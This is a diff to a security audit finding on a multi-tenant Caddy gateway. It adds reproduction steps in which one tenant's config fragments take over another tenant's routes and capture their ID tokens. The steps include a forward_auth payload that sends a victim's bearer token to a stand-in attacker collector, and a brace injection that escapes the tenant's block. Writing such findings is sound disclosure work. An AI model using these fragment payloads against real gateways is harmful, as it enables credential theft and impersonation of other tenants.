@@ -31,6 +31,8 @@ moves every `/deploy` request, with its headers, to the attacker. For two tenant
 
 1. `tenant-victim` deploys `route /orders/* { respond "victim" }`. `aaa-attacker` then deploys `route /orders/* { respond "attacker" }`. Both deploys return 200, and `GET /orders/1` returns `attacker`.
 2. `zzz-attacker` deploys `rewrite /deploy /zzz-stolen` plus `route /zzz-stolen { respond "captured auth={http.request.header.Authorization} svc={http.request.header.X-Service-Name}" }` (200). A victim's `POST /deploy` through the Caddy listener with `Authorization: Bearer victim-id-token` and `X-Service-Name: orders` returned `200 captured auth=Bearer victim-id-token svc=orders`. The victim's client sees a 200 and believes the deploy worked.
+3. `zzz-attacker` deploys `forward_auth /deploy <collector> { uri /collect }`. A victim's `POST /deploy` through the Caddy listener sent its `Authorization: Bearer victim-id-token` header to the collector before reaching caddygee-server.
+4. `zzz-attacker` deploys `}` followed by `http://<gateway host>:<port> { respond ... }`. The fragment passes both gates, and Caddy routes every request for that Host, including `/deploy`, to the attacker's site block instead of the shared one. `POST /deploy` returned `200 captured Bearer victim-id-token`.
 
 ## Impact
 A tenant can serve or proxy any other tenant's API paths (read their clients' credentials and request bodies, return forged responses), and can collect the ID tokens that other tenants' CI sends to `/deploy`. A captured token is accepted by `/deploy` until it expires (about an hour), letting the attacker replace or delete the victim's fragments, or list them with `GET /deploy`. It does not need SRV-01's admin-API access, so it survives a fix that only blocks loopback upstreams.
